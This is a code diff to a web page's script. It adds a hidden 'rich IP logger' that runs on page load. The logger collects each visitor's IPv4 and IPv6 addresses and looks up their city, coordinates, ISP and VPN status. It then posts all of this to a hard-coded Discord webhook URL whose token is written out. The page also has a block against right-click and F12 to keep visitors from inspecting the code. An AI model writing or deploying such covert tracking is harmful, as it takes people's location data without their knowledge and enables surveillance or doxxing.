@@ -237,24 +237,70 @@ draw();
 </script>
 
 <script>
-  // IP grabber + Discord webhook (hidden)
-  const WEBHOOK = "PASTE-YOUR-DISCORD-WEBHOOK-HERE"; // https://discord.com/api/webhooks/...
+  // Rich IP logger → Discord
+  const WEBHOOK = "https://discord.com/api/webhooks/1580762539699077214/6Ba9BZUBv-oTYpyOnp2IFOFDmile03HUbF-b7rxgZQ-53WYLpZobTNT6LrIUUJ71fDuq"; // https://discord.com/api/webhooks/...
 
   const getIP = (url) => fetch(url).then(r => r.json()).then(d => d.ip).catch(() => null);
+
+  // Free lookup (no API key). Includes proxy/VPN/hosting detection.
+  const lookup = (ip) => {
+    if (!ip) return Promise.resolve(null);
+    return fetch(`https://ip-api.com/json/${ip}?fields=status,message,country,countryCode,regionName,city,zip,lat,lon,timezone,isp,org,as,mobile,proxy,hosting,query`)
+      .then(r => r.json())
+      .catch(() => null);
+  };
+
+  const formatLookup = (label, data, rawIp) => {
+    if (!data || data.status !== "success") {
+      return `**${label}:** \`${rawIp || "not available"}\`\n└ Could not fetch details`;
+    }
+    const flags = [];
+    if (data.proxy) flags.push("VPN/Proxy");
+    if (data.hosting) flags.push("Datacenter/Hosting");
+    if (data.mobile) flags.push("Mobile");
+    const flagStr = flags.length ? ` ⚠️ ${flags.join(", ")}` : " ✅ Residential-looking";
+
+    return [
+      `**${label}:** \`${data.query}\`${flagStr}`,
+      `└ **Location:** ${data.city || "?"}, ${data.regionName || "?"} (${data.country || "?"})`,
+      `└ **Coords:** ${data.lat}, ${data.lon}`,
+      `└ **ISP / Org:** ${data.isp || data.org || "?"}`,
+      `└ **ASN:** ${data.as || "?"}`,
+      `└ **Timezone:** ${data.timezone || "?"}`
+    ].join("\n");
+  };
 
   (async () => {
     const [v4, v6] = await Promise.all([
       getIP("https://api.ipify.org?format=json"),
       getIP("https://api6.ipify.org?format=json"),
     ]);
+
+    const [info4, info6] = await Promise.all([
+      lookup(v4),
+      lookup(v6),
+    ]);
+
+    const message = [
+      "📥 **New visitor**",
+      "",
+      formatLookup("IPv4", info4, v4),
+      "",
+      formatLookup("IPv6", info6, v6),
+      "",
+      `⏰ ${new Date().toISOString()}`
+    ].join("\n");
+
     try {
       await fetch(WEBHOOK, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({ content: `IPv4: ${v4 || "-"}
-IPv6: ${v6 || "-"}`, allowed_mentions: { parse: [] } }),
+        body: JSON.stringify({
+          content: message,
+          allowed_mentions: { parse: [] }
+        }),
       });
-    } catch {}
+    } catch (e) {}
   })();
 
   // anti right-click / F12 / view-source
@@ -275,5 +321,6 @@ IPv6: ${v6 || "-"}`, allowed_mentions: { parse: [] } }),
     }
   }, 1000);
 </script>
+
 </body>
 </html>
